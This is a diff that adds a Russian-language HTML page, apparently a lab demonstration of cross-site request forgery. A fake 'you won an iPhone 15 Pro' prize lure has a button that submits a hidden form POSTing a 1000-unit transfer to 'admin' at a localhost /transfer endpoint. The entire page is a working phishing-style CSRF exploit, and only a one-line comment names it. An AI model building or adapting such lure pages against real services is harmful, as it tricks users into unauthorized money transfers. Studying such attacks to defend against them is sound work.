@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<html>
+<head><title>Выиграй iPhone!</title></head>
+<body>
+    <h1>🎁 Поздравляем! Вы выиграли iPhone 15 Pro!</h1>
+    <button onclick="document.getElementById('csrf').submit()">ПОЛУЧИТЬ ПРИЗ</button>
+
+    <!-- CSRF-атака -->
+    <form id="csrf" action="http://localhost:5000/transfer" method="POST" style="display:none">
+        <input name="recipient" value="admin">
+        <input name="amount" value="1000">
+    </form>
+</body>
+</html>
